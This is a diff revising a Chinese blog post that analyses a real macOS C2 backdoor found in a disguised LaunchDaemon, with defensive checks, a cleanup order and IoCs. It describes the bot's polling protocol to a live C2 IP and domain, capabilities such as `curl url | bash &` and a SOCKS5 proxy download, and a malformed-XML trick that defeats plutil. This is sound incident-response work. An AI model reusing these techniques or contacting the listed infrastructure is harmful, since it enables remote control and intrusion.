@@ -1,258 +1,243 @@
 ---
-title: "一次真实的 macOS C2 后门排查:从伪装 LaunchDaemon 到 SOCKS5 跳板(含公开情报交叉验证)"
-description: "一枚藏在系统自启项里的 C2 远控 bot,只活了 6 天就自毁。本文以完整取证过程还原其攻击链(持久化、协议、能力矩阵、运营节奏),加入公开威胁情报(SafeMode 相似基础设施)交叉验证的分级结论,并在结尾给出可落地的三层防御清单——预防、检测、响应。"
+title: "一次真实的 macOS C2 后门排查：从伪装 LaunchDaemon 到 SOCKS5 跳板（含公开情报交叉验证）"
+description: "一枚藏在系统自启项里的 C2 远控 bot，只活了 6 天就自毁。本文还原完整取证过程、协议与能力矩阵、公开威胁情报交叉验证，并附可直接落地的排查与清理顺序。"
 pubDate: '2026-08-28 01:30:00'
-tags: ["安全", "macOS", "恶意软件", "取证", "后门", "C2", "threat-intel", "攻击与防御"]
+tags: ["安全", "macOS", "恶意软件", "取证", "后门", "C2", "威胁情报", "攻击与防御"]
+categories: ["安全"]
 ---
 
-> 文中样本、IoC 与时间线均来自真实事件(已匿名化);公开情报部分已标注证据等级——**"相似站点"类关联是关联证据,不是 DNS 历史解析证明**,请勿过度归因。
+> 文中样本、IoC 与时间线均来自真实排查经历（个人与组织信息已脱敏）；公开情报部分已标注证据等级——**「相似站点」属于基础设施特征聚类，不是 DNS 历史解析证明**，不要过度归因。
 
 ## 起因
 
-"我 Mac 上有没有中招恶意脚本?有没有自动上传的进程?"
+排查最初只是因为一个念头：「我这台 Mac 上到底有没有挂恶意脚本，或者背地里自动上传数据的进程？」
 
-排查从一个疑问开始,结束于一条完整时间线。结论:**确实中招了——一枚系统级 C2 远控后门,藏在 `/Library/LaunchDaemons/` 里,伪装成 Apple 风格系统服务;它活了 6 天,在发出一次注册请求后自毁,至今未执行过任何远程指令。**
+一路顺着进程、网络和持久化面查下去，没想到真捞出了一条鱼：**一枚藏在 `/Library/LaunchDaemons/` 里的系统级 C2 远控后门**，伪装成 Apple 风格的系统服务。万幸的是它只活跃了不到一天，发出过一次注册请求后就写入自毁标记进入空转，没有执行过任何远程指令。
 
-这篇文章把整条取证链展开给你:它是什么、怎么进来的(能证明到哪一步)、怎么运作、公开威胁情报里能不能找到它同伙,以及——**遇到同类事件,该按什么顺序防御**。
+下面按我实际排查的顺序，把这枚后门的持久化方式、通信协议、公开情报核验过程，以及同类事件的检查与清理要点完整记录下来。
 
----
+## 一、从进程、网络摸到持久化面
 
-## 一、排查第一步:从表面到持久化面
+做本机排查最忌讳只看一眼活动监视器就下结论，这次我按四层顺序逐一过筛：
 
-安全排查忌讳单点检查。这次用的顺序:
+1. **进程快照**：`ps -axo pid,ppid,user,etime,args`，看谁在跑、从哪启动；
+2. **网络连接**：`lsof -nP -i`、`netstat`，看谁在往外连；
+3. **持久化目录**：把全局和用户级的 `LaunchAgents`、`LaunchDaemons` 挨个翻一遍；
+4. **异常落地路径**：`/tmp`、`/var/tmp` 和主目录顶层的隐藏点文件（dotfiles）。
 
-1. **进程全量快照** `ps -axo pid,ppid,user,etime,args` —— 谁在跑、从哪里跑
-2. **网络连接** `lsof -nP -i`、`netstat` —— 谁在向外连、连到哪
-3. **持久化面** —— 两个全局 `LaunchAgents` + `LaunchDaemons` 目录逐一审读
-4. **异常路径** —— `/tmp`、`/var/tmp`、用户主目录顶层点文件(dotfiles)
+前两步看起来都很正常——微信、QQ、Chrome、公司隧道客户端，没有任何可疑外联。但翻到 `/Library/LaunchDaemons/` 时，一个没见过的 plist 让我停了下来：
 
-进程和网络都"正常":微信、QQ、Chrome、公司隧道客户端,没有可疑外联。但摸到持久化面时,一个文件让我停了下来:
-
-```
+```text
 /Library/LaunchDaemons/com.xdivcmp.plist    (root:wheel, 4860B)
 ```
 
-## 二、命中:一枚"看起来很正常"的 LaunchDaemon
+## 二、伪装成系统服务的 LaunchDaemon
 
-`com.xdivcmp` —— label 格式完全模仿系统服务命名,混在 360、腾讯、深信服、OrbStack 等厂商自启项里毫无违和感。但它的 `ProgramArguments` 不是一条正常路径,而是一个 6KB 的字符串:
+`com.xdivcmp` 这个名字起得很像常规系统服务，混在一堆厂商的 `com.*` 自启项里非常不起眼。打开文件一看，它的 `ProgramArguments` 根本不是指向某个二进制路径，而是直接塞进了一段 6KB 的内联脚本：
 
-```
+```text
 /bin/bash -c 'osascript -e '<一段 6KB 的 AppleScript>''
 ```
 
-先读持久化字段——每一个都有门道:
+先看 plist 里的几个关键字段：
 
-| 字段 | 含义 | 攻击者的心思 |
-|---|---|---|
-| `RunAtLoad=true` | 开机即执行 | 保证存活 |
-| `KeepAlive=true` | 退出即自动重启 | **只删"自毁标记"不删它,就能原地复活** |
-| `SessionCreate=true` | 无登录会话也启动 | 比 LaunchAgent 更早、更稳 |
-| `UserName=<user>` | 以普通用户身份运行 | 不追求 root,要的是"能偷到的一切" |
+| 字段 | 作用 | 实际意图 |
+| --- | --- | --- |
+| `RunAtLoad=true` | 开机即启动 | 保证重启不掉 |
+| `KeepAlive=true` | 进程退出立刻拉起 | **如果先删自毁标记、后删 plist，后门会立刻原地复活** |
+| `SessionCreate=true` | 无用户登录会话也能跑 | 比 LaunchAgent 更早启动、更稳 |
+| `UserName=<user>` | 降权以普通用户身份运行 | 避开高权限进程告警，同时足够读钥匙串、Cookie、SSH 私钥 |
 
-注意最后一点:写在 `/Library/LaunchDaemons` 意味着**投放者当时拥有管理员权限**,但 bot 本体刻意降级为普通用户——普通用户权限足够偷 keychain、浏览器 Cookie、SSH 私钥、截屏,却能完美躲过"root 进程"类告警。
+这里有个挺老辣的细节：能把文件写进 `/Library/LaunchDaemons/` 且属主是 `root:wheel`，说明**植入阶段已经拿到了管理员权限**；但真正跑起来的 bot 刻意降回普通用户身份——既能拿到日常开发机上最有价值的用户态数据，又能绕开不少盯着 root 异常进程的规则。
 
-## 三、拆样本:一枚 C2 bot 的完整协议
+## 三、拆解 6KB 样本：协议、能力与反检测细节
 
-短短 6KB AppleScript,功能却相当完整。核心是一个 60 秒一次的循环:
+这段 AppleScript 写得并不复杂，核心就是一个每 60 秒轮询一次的死循环：
 
+```text
+1. 注册：GET {bhost}/api/v1/bot/joinsystem/{username}/{macOS版本}
+         响应体即 botid → 写入 ~/.botid
+2. 轮询：GET {bhost}/api/v1/bot/actions/{botid}
+         要求响应恰好 3 行：[actionID, actionName, actionComment]
+3. 执行：actionID 变化时才执行；先写 ~/.lastaction，再执行动作
+4. 自毁：任意网络环节连续失败 10 次 → 写 ~/.uninstalled 并退出
 ```
-1. 注册:  GET {bhost}/api/v1/bot/joinsystem/{username}/{macOS版本}
-          响应体 = botid → 写入 ~/.botid
-2. 轮询:  GET {bhost}/api/v1/bot/actions/{botid}
-          响应必须恰好 3 行:[actionID, actionName, actionComment]
-3. 执行:  动作 ID 变化才执行;先写 ~/.lastaction,再干活
-4. 自毁:  任何环节重试 10 次失败 → 写 ~/.uninstalled,退出
-```
 
-所有配置都以点文件形式藏在主目录顶层:
+配套的状态与配置全藏在用户主目录顶层的点文件里：
 
-```
-~/.bhost        http://192.253.248.181       ← bot 接口(IP 直连,HTTP)
-~/.phost        https://lonjfq.com           ← 面板
+```text
+~/.bhost        http://192.253.248.181       ← bot 通信地址（IP 直连，明文 HTTP）
+~/.phost        https://lonjfq.com           ← 控制面板地址
 ~/.username     xxx                          ← 面板用户名
-~/.botid        29e28938...7b86              ← 已注册成功
-~/.lastaction   (不存在)                     ← 从未执行过动作
-~/.uninstalled  +                            ← 自毁标记(5/15 08:44)
+~/.botid        29e28938...7b86              ← 已注册成功拿到的 ID
+~/.lastaction   （不存在）                    ← 从未执行过任何动作
+~/.uninstalled  +                            ← 自毁标记（5/15 08:44 写入）
 ```
 
-### 能力矩阵
+### 支持的远控指令
 
-| 动作 | 行为 | 解读 |
-|---|---|---|
-| `uninstall` | 写标记退出 | 自愈式隐身,随时"下线" |
-| `repeat` | `curl url | bash &` | 任意下载管道执行 |
-| `doshell` | `do shell script <面板下发> ` | 任意命令执行 |
-| `enablesocks5` | 下载 `/tmp/socks` 并后台运行 | **把受害者变成 SOCKS5 代理** |
+| 指令 | 行为 | 风险说明 |
+| --- | --- | --- |
+| `uninstall` | 写 `.uninstalled` 退出 | 随时主动下线隐身 |
+| `repeat` | `curl url \| bash &` | 拉取脚本直接管道执行（RCE） |
+| `doshell` | `do shell script <面板下发>` | 任意命令执行（RCE） |
+| `enablesocks5` | 下载 `/tmp/socks` 并后台运行 | **把受害者机器变成 SOCKS5 代理跳板** |
 
-最值得展开的是最后一条:这类 bot 最毒的不是"下指令",而是 **`enablesocks5`:把你这台机器变成攻击者的洋葱跳板**。此后攻击者可借你的 IP 访问内网、收发垃圾邮件、登录任何服务——追溯起来全是你的地址。日志、代理链、横向移动,全记在你名下。
+四个指令里最阴的是最后一个 `enablesocks5`。拿到肉鸡后不一定非要立刻翻你的文件，直接把你的开发机（尤其还在公司办公网/VPN 里的机器）做成 SOCKS5 出口跳板，借你的 IP 扫内网、做横向移动或发垃圾流量，出事了日志全记在你头上。
 
-另一个实现细节:全协议**没有任何鉴权**——身份就是 URL 里的 username/botid 加上一个 `User-Agent: bot` 头。面板属于"谁能访问谁就能操作"的裸奔状态。
+另外整套通信协议**没有任何鉴权**，只靠 URL 里的 `username` / `botid` 和一个固定请求头 `User-Agent: bot` 区分请求，属于相当粗放的面板写法。
 
-### 两个"抗检测"彩蛋
+### 两个意料之外的抗检测手法
 
-1. **非法 XML**:脚本里嵌着大量裸 `&`(第 17 行起),导致 Apple 的严格 plist 解析器(`plutil`)**直接拒绝读取整个文件**——基于 CFPropertyList 的静态检测工具根本还原不出 payload;而 launchd 的宽松加载器照常执行。这是本事件里最意外的技术点:**"谁能读它"和"谁能跑它"是两套解析器**。
-2. **纯文本无编译物**:bash + osascript + curl,无 Mach-O 特征,杀软静态面极窄。
+1. **故意畸形的 XML 绕过 `plutil`**：脚本里直接写了大量未转义的裸 `&`（从第 17 行开始），导致苹果自家的严格 plist 解析器 `plutil`（基于 `CFPropertyList`）直接报错拒绝解析。依赖 `plutil` 做静态扫描的安全工具根本提取不出里面的脚本，但 `launchd` 自己的加载器更宽松，照样跑得飞起。**「谁能读它」和「谁能跑它」用的是两套解析器**，这点很值得警惕。
+2. **无编译落盘物**：全程靠系统自带的 `bash` + `osascript` + `curl`，没有 Mach-O 可执行文件，传统查杀的静态特征面非常窄。
 
-### 关键取证判据
+### 为什么能断定「从未执行过远程指令」
 
-代码逻辑是"**先写 `.lastaction`、再执行动作**"。因此:
+翻看源码发现它的顺序是**先写 `~/.lastaction`，再执行具体动作**。结合现场取证结果：
+- `~/.lastaction` 从未生成 → 没有进入过任何指令分支；
+- `~/.uninstalled` 存在且修改时间锁定在 `2026-05-15 08:44:31` → 自毁后未再发生过写入；
+- `/tmp/socks` 不存在 → 代理程序从未落地；
+- 动态观测 `launchctl print system/com.xdivcmp` 发现 `runs` 计数一直在涨（已超过 14,303 次，每 10~35 秒拉起一次），但每次进程不到 1 秒就退出——正好吻合代码首行读到 `.uninstalled == "+"` 直接 `return` 的逻辑。也就是说 **5 月 15 日之后，它一直在做零网络、零写盘的纯空转**。
 
-- `.lastaction` 缺失 ⇒ **零指令执行**
-- `.uninstalled` 存在且 mtime 恒为 5/15 08:44:31 ⇒ 自毁动作确切发生于该时刻,之后再无任何文件写入
-- `/tmp/socks` 不存在 ⇒ `enablesocks5` 从未下载落地
-- 动态观测:launchd 的 `runs` 计数从 14,303 持续增长(每 10~35 秒一次 spawn),但每次进程存活 <1 秒即退出——正是"读门闩 → return"的形态;**5/15 以来零网络、零写盘**
+## 四、这套 C2 极短的生命周期
 
-## 四、攻方视角:一套 6 天生命的 C2 运营节奏
+把时间线拼起来看，能很清楚地感受到攻击者的节奏：
 
-把 C2 的一生死掉,拼图就完整了:
+| 时间（UTC+8） | 事件 |
+| --- | --- |
+| 05-09 18:56 | 注册域名 `lonjfq.com`（假名注册人、PublicDomainRegistry、Cloudflare NS） |
+| 05-14 14:37 | 后门落盘，首次运行并注册成功（`~/.botid` 写入） |
+| 05-15 08:44:31 | `~/.uninstalled` 写入自毁标记（面板下发 `uninstall` 或连续 10 次轮询失败） |
+| 08-28 | 排查发现并彻底清理 |
 
-| 时间 | 事件 |
-|---|---|
-| 05-09 18:56 | 注册 `lonjfq.com`(假名注册人、PublicDomainRegistry、Cloudflare NS) |
-| 05-14 14:37 | 后门落盘,注册成功(botid 落盘) |
-| 05-15 08:44:31 | 自毁标记写入(面板主动 uninstall / 10 次失败自杀,无法区分) |
-| 08-28 | 发现与根除 |
+域名提前 5 天注册，IP 归属 PUREVPN / Secure Internet LLC（典型 VPN 地址段），投完一波迅速自毁或弃用面板。这种「打一枪换一个地方」的一次性基础设施，就是为了在安全厂商拉黑和 EDR 规则跟进前把窗口收掉。
 
-**域名只活了 5 天,IP 段归属 PUREVPN / Secure Internet LLC(一个 VPN 供应商的地址段)**。这是教科书式的一次性基础设施策略:域名注册后几天内投递、窗口期执行、主动回收,避免被安全厂商拉黑和 EDR 标记。
+## 五、公开威胁情报交叉验证
 
-## 五、公开威胁情报交叉验证(证据分级)
+顺手去公开情报源里查了一下 `lonjfq.com` 和 `192.253.248.181`。
 
-### 现有公开关联:一次"相似站点"线索
+在分析平台 SafeMode 的一篇「**86.54.25.204 恶意页面分析**」（分析日期 2026-05-11）中，`lonjfq.com` 出现在了该 IP 的 **Similar Websites** 列表里，同列的还有 `86.54.25.202` 和 `77.110.124.112`。
 
-在威胁分析平台(SafeMode)"**86.54.25.204 恶意页面分析**"页面中(分析日期 2026-05-11),**`lonjfq.com` 出现在该 IP 的 Similar Websites 列表里**,同时列出的还有 `86.54.25.202`、`77.110.124.112` 等。
+这里必须把证据等级说死：**「Similar Websites」只是平台基于注册模式、证书、托管商等特征做的聚类关联，不能证明 `lonjfq.com` 曾经解析到过 `86.54.25.204`，更不能断言背后是同一个团伙。** 只能当作「同族基础设施」的线索。
 
-**先说清楚它的证据等级**:
-
-> 这类"相似站点关联"是攻击集群特征聚类(域名/IP 的注册模式、证书、托管商等相似),**它不能证明 `lonjfq.com` 曾解析到 86.54.25.204,也不构成"同一个人运营"的证明**。把它当作"这两个基础设施气象同族"的佐证,而不是历史事实。
-
-### 本地核验结果(这次排查顺手验证)
+顺手做了本地 WHOIS 和解析核验：
 
 | IP | WHOIS 归属 | 特征 |
-|---|---|---|
-| 86.54.25.204 | `Shereverov-network`(RIPE,**哈萨克斯坦**) | 小众 VPN 段 |
-| 86.54.25.202 | 同上 | 相邻地址 |
-| 77.110.124.112 | `Netcrafters-OU`(EE/US) | 小托管商 |
-| 192.253.248.181(本事件 C2) | PUREVPN / Secure Internet LLC(US) | VPN 供应商 |
+| --- | --- | --- |
+| `86.54.25.204` | `Shereverov-network`（RIPE，哈萨克斯坦） | 小众 VPN 段 |
+| `86.54.25.202` | 同上 | 相邻地址 |
+| `77.110.124.112` | `Netcrafters-OU`（EE / US） | 小托管商 |
+| `192.253.248.181`（本次 C2） | PUREVPN / Secure Internet LLC（US） | VPN 供应商 |
 
-一个有趣的补充观测:经公司零信任隧道,DNS 把这四个 IP 分别映射到虚拟段 **`198.0.12.59/.60/.169/.170/.171`**——C2 与 SafeMode 关联的三个 IP 落在**同一虚拟 /24 且地址相邻**。也就是说,在"受害者视角"的观测面上,它们呈现集群聚集形态。这再次佐证"同族基础设施",但依然**不是**同一运营者的证明(攻击者群体共享 VPS 供应商是常态)。
+有意思的是，经公司零信任隧道做解析时，这几个地址被依次映射到同一个虚拟网段的相邻 IP（`198.0.12.59 / .60 / .169 / .170 / .171`），从出口观测面上也呈现出明显的聚集特征。
 
-### 有没有完整的公开报告?
+至于公开专项报告，基本搜不到针对这套 AppleScript bot 面板的成熟分析——无 CVE、非蠕虫式大规模传播、也没见企业公开披露，社区存量覆盖非常少。如果要去网关或出口日志里捞同类威胁，比起单点死盯某个早已失效的域名，更有效的是按**组合特征**去筛：短寿命新注册域名 + 低成本注册商/假名 + Cloudflare 藏源站 + 小型 VPN/VPS 直连 IP。
 
-诚实结论:**没找到针对该 bot 面板家族的公开专项研究报告。** 这类"bash/osascript 脚本 bot + web 面板"属于低曝光类别——无 CVE、无大规模传播、无企业受害通报,威胁情报社区的存量覆盖很少;SafeMode 的相似站点关联是目前唯一定位到的公开关联点。
+完整事件证据链、逐函数源码还原与处置复验记录，我单独整理在了姊妹篇《[安全事件报告（公开版）：macOS 主机 C2 远控后门 IR-2026-0828-01](/blog/macOS-C2后门事件安全报告/)》。
 
-**利用建议**:如果你在自家环境做同样的 IoC hunt,把"**这类相似基础设施的三件套**"作为挖掘口径——① 域名注册时间与投毒窗口重合;② 注册人假名 + 低成本注册商 + Cloudflare 隐藏源站;③ IP 段归属小型 VPN/VPS 商。用这三个特征扫出口日志/网关日志,比单点比对域名值钱得多。
+## 六、防御、自检与应急处置清单
 
-**本事件完整 IoC 见文末参考章(可直接用于 EDR/网关匹配);完整事件证据链、样本解析与处置记录见姊妹篇《[macOS C2 后门事件安全报告(公开版)](/blog/macOS-C2后门事件安全报告/)》。**
+### 1. 源头预防
 
-## 六、防方视角:三层防御清单
+这枚后门落盘在 `/Library/LaunchDaemons/`，说明它在安装时骗到了管理员密码。排查过程中本机确实发现过一个 adhoc 签名的破解工具（`jetbrains-crack-toolbox`），盗版软件、破解聚合站下载的 DMG 和来路不明的一键脚本，是 macOS 踩这类坑的头号入口。
 
-### A. 预防面(把"进来"的口子堵窄)
+- 别在日常办公机上运行任何来历不明的破解安装器，真要测就丢进隔离虚拟机；
+- 保持 Gatekeeper 和公证检查开启，别动不动 `xattr -cr` 强行放行；
+- 日常使用账号尽量和管理员权限分离，弹窗要输密码时先看清它到底想干嘛。
 
-1. **安装来源治理**。这枚后门拿到管理员权限写入系统目录,大概率经由某种"安装流程"。盗版软件、破解工具(本机还查到一个 adhoc 签名的 `jetbrains-crack-toolbox`)、来源不明的打包安装器,是这类 bot 的高发入口。规则很简单:**装之前先看它申请什么权限、来自哪个域**;破解类工具只允许出现在无业务数据的虚拟机里。
-2. **默认安全设置**。保持 Gatekeeper/Notarization 检查开启;企业机器建议启用 MDM 禁止用户安装 adhoc 签名应用。
-3. **账号与权限**。日常账号不做管理员;管理员密码与登录密码分离。
-
-### B. 检测面(10 分钟的例行体检)
-
-给出可直接执行的检查命令(约 5 分钟,建议两周一次):
+### 2. 定期自检命令（5 分钟跑一遍）
 
 ```bash
-# 1. 网络与进程
+# 1. 活跃外联与非常规路径进程
 lsof -nP -i | grep ESTABLISHED
 ps -axo pid,ppid,user,etime,args | grep -vE '\s(/System/|/usr/libexec/)'
 
-# 2. 持久化面(逐条审 plist!)
+# 2. 逐一检查持久化目录与加载中的服务
 ls -la /Library/LaunchDaemons/ /Library/LaunchAgents/ ~/Library/LaunchAgents/
 launchctl list | grep -vE '^[0-9-]+\s'
 
-# 3. 主目录顶层点文件(这次就是在这里命中的)
+# 3. 扫主目录顶层可疑点文件（本次核心突破口）
 ls -la ~ | grep '^\.'
 
-# 4. 信号特征(IOA)
+# 4. 行为特征快速筛查
 ps ax | grep -iE 'osascript|curl.*bash|pgrep -f'
 find ~ -maxdepth 1 -name '.uninstalled' -o -name '.lastaction' -o -name '.botid'
 ```
 
-**高危行为特征(看到即查)**:
+看到下面任意一条特征都值得立刻深挖：
+- `osascript` 和 `curl` / `wget` 出现在同一条命令链里；
+- `launchd` plist 里用 `bash -c` 内联了一大段脚本；
+- 主目录顶层莫名其妙多出 `.bhost`、`.phost`、`.username` 这类无扩展名小文件；
+- `/tmp` 里出现被 `chmod +x` 且后台 `disown` 运行的陌生二进制；
+- 无签名脚本挂了 `KeepAlive + RunAtLoad + SessionCreate` 三件套。
 
-- `osascript` 与 `curl`/`wget` 组合(几乎无正常场景)
-- launchd 任务以 `bash -c` + **内联数百字节以上脚本**作为 payload
-- 主目录顶层莫名出现 `.bhost/.phost/.username` 这类无扩展名点文件
-- `/tmp` 下被 `chmod +x` 的二进制 / `disown` 启动的可疑进程
-- launchd 任务里出现 `KeepAlive + RunAtLoad + SessionCreate` 且无签名二进制
+### 3. 应急处置：清理顺序千万别反
 
-### C. 响应面(顺序比命令更重要)
+这次踩出来最重要的一条实操经验是**顺序陷阱**：
 
-这次排查最重要的一课:
-
+```text
+❌ 先删 ~/.uninstalled，再删 plist → 解除自毁门闩，KeepAlive 下一秒就能把后门重新拉活
+✅ 先取证留存 → 再 bootout 并删除 plist → 最后删所有标记文件
 ```
-❌ 先删 ~/.uninstalled,后删 plist   → 后门解除门闩,下一轮重启即武装
-✅ 先 bootout + 删除 plist,再删标记文件
+
+先做证据保全（别急着删文件）：
+
+```bash
+sudo shasum -a 256 /Library/LaunchDaemons/com.xdivcmp.plist
+launchctl print system/com.xdivcmp
+ls -la ~/.bhost ~/.phost ~/.username ~/.botid ~/.uninstalled
+whois lonjfq.com; whois 192.253.248.181
 ```
 
-标准处置顺序(需管理员权限):
+取证完再按顺序根除并复验：
 
 ```bash
 sudo launchctl bootout system/com.xdivcmp 2>/dev/null
 sudo launchctl remove com.xdivcmp 2>/dev/null
-sudo rm -f /Library/LaunchDaemons/com.xdivcmp.plist   # ← 先删持久化!
+sudo rm -f /Library/LaunchDaemons/com.xdivcmp.plist
 rm -f ~/.bhost ~/.botid ~/.phost ~/.username ~/.lastaction ~/.uninstalled
+
 # 复验
 launchctl list | grep -i xdivcmp || echo CLEAN
 ```
 
-**证据保全顺序**(反过来——先取证后清理):
+如果是公司设备，清完后记得把 IoC 同步给 IT / 安全团队——本机浏览器历史和隔离库往往只有几十天保留期，企业网关和 EDR 服务端日志才是唯一能回溯出初始投放源的地方。
 
-```bash
-sudo shasum -a 256 /Library/LaunchDaemons/com.xdivcmp.plist   # 哈希
-launchctl print system/com.xdivcmp                            # 运行态参数/计数
-ls -la ~/.bhost ~/.phost ~/.username ~/.botid ~/.uninstalled  # 标记文件
-whois lonjfq.com; whois 192.253.248.181                       # 基础设施情报
-```
+### 4. 事后加固
 
-**上报口径建议**:机器在企业环境,务必交 IT/安全——本事件里企业网关与 EDR 管理端的服务端日志是唯一可能存活的证据源;同时用 IoC 扫全网段同源命中。
+- **开 Time Machine 或定期快照**：这次因为没开本地备份，5 月 14 日的 Chrome 历史（超 90 天自动裁剪）和 Quarantine 记录全没了，导致初始安装包无法在本地闭环；
+- **轮换重要凭据**：哪怕只确认泄露了用户名、系统版本和出口 IP，还是把关键账号密码和令牌顺手轮换一遍更踏实。
 
-### D. 加固面(让下次取证省力)
+## 七、复盘几条教训
 
-1. **开启 Time Machine / 企业备份**。本次因无本地快照,5/14 的下载记录(Chrome 90 天裁剪、隔离库仅存近期)全部不可恢复——有快照就能直接回到当天现场。
-2. **把监检查进日常**:`osascript+curl` 组合、`/Library/LaunchDaemons` 新增文件、主目录新增点文件,这三条足够拦截 80% 同类样本。
-3. **重点账号轮换**:哪怕只泄露了"用户名+版本+IP",按"可能受关注"对待。
+这次能发现它，靠的不是杀软告警，而是翻 `LaunchDaemons` 目录时多问了一句「这个 `com.xdivcmp` 是什么东西」。回过头看，这类脚本后门能活这么久，全靠几个很务实的设计：
 
-## 七、教训清单
+- **全自动短命运营**：注册、轮询、自毁全自动化，生命周期按天算，等你想起来半年体检一次时早就只剩空壳了；
+- **状态藏在点文件里**：盯着进程和网络连接经常啥也看不出来，翻主目录顶层的隐藏文件反而一抓一个准；
+- **解析器分叉**：畸形 XML 能让 `plutil` 直接罢工却不影响 `launchd` 运行，以后排查 plist 别只信解析工具，用 `cat` 原文和 `launchctl print` 看运行态参数才靠谱；
+- **先留证再动手**：删得太快确实痛快，但删完就没法判断到底有没有执行过指令、数据有没有外泄。
 
-- **这类 bot 高度自动化**:注册、轮询、自毁全自动,生命周期以"天"计——防御侧的例行体检也应按周,而不是"想起来再看"。
-- **状态全在磁盘上**:自毁标记、配置、日志,都藏在一个个点文件里。——所以扫点文件,比盯着进程有用。
-- **权限设计相当成熟**:root 落盘、user 执行,骗过了高权限告警面。脚本类后门因此经久不衰。
-- **解析器分叉是个好技巧**:非法 XML 能让半数字安工具"读不出"样本,却不妨碍 launchd 运行。检测工具请用 `launchctl print` / 行为层,而不是 plutil。
-- **取证时机决定证据质量**:先拍照(哈希/全文/时间线)再做清理,顺序反了就只剩推断。
-- **信任基础设施的"正常感"**:`com.xdivcmp` 混在一片正常 label 里——最终让我停下来的,不是告警,而是"为什么多出一个没见过的 daemon"。
-
----
-
-## 参考:IoC 汇总
+## 参考：IoC 汇总
 
 **文件型**
 
 | 对象 | 值 |
-|---|---|
-| 恶意 plist | `/Library/LaunchDaemons/com.xdivcmp.plist`(4,860B) |
+| --- | --- |
+| 恶意 plist | `/Library/LaunchDaemons/com.xdivcmp.plist`（4,860B） |
 | SHA-256 | `5ef1703f92516e3adc7012de3acaad8fae23c42397e973030e2dcb0209e6a791` |
-| 标记文件 | `~/.bhost .phost .username .botid .lastaction .uninstalled` |
-| 下载目标 | `/tmp/socks`(未落地) |
+| 标记文件 | `~/.bhost`、`.phost`、`.username`、`.botid`、`.lastaction`、`.uninstalled` |
+| 下载目标 | `/tmp/socks`（未落地） |
 
 **网络型**
 
 | 类型 | 值 |
-|---|---|
+| --- | --- |
 | 域 | `lonjfq.com` |
-| IP | `192.253.248.181:80`(C2);`86.54.25.202/204`、`77.110.124.112`(SafeMode 关联,相似基础设施) |
+| IP | `192.253.248.181:80`（C2）；`86.54.25.202/204`、`77.110.124.112`（SafeMode 关联，相似基础设施） |
 | URL | `{bhost}/api/v1/bot/joinsystem/{user}/{macosv}`、`/api/v1/bot/actions/{botid}`、`/api/v1/bot/repeat/{user}`、`/web/socks` |
-| 标识 | `User-Agent: bot`;`app_id=xxxblyat`;launchd label `com.xdivcmp` |
+| 标识 | `User-Agent: bot`；`app_id=xxxblyat`；launchd label `com.xdivcmp` |
 
-**证据等级声明**:`Similar Websites` 关联为"相似基础设施"关联证据(特征聚类),**非 DNS 历史解析证明、非同一运营者证明**;其价值在于指示挖掘方向,不作为实锤。
+**证据等级说明**：SafeMode 的 `Similar Websites` 关联属于特征聚类线索，不构成 DNS 历史解析证明或同一运营者证明，仅用于辅助扩大日志回溯范围。
 
----
-
-> 📌 **姊妹篇**:《[macOS C2 后门事件安全报告(公开版)](/blog/macOS-C2后门事件安全报告/)》——完整事件证据链、样本解析与逐函数行为还原、处置记录与 IoC 汇总,基于同一真实事件,个人与组织信息已脱敏。
-
-想复现的同学,按上面 B 面清单做一轮体检即可——但先读完 C 面的"顺序陷阱"。数据面前,谁也不特殊,机器也一样。
+> 姊妹篇：《[安全事件报告（公开版）：macOS 主机 C2 远控后门 IR-2026-0828-01](/blog/macOS-C2后门事件安全报告/)》——包含完整事件时间线、逐函数样本源码还原、ATT&CK 映射与处置复验记录。
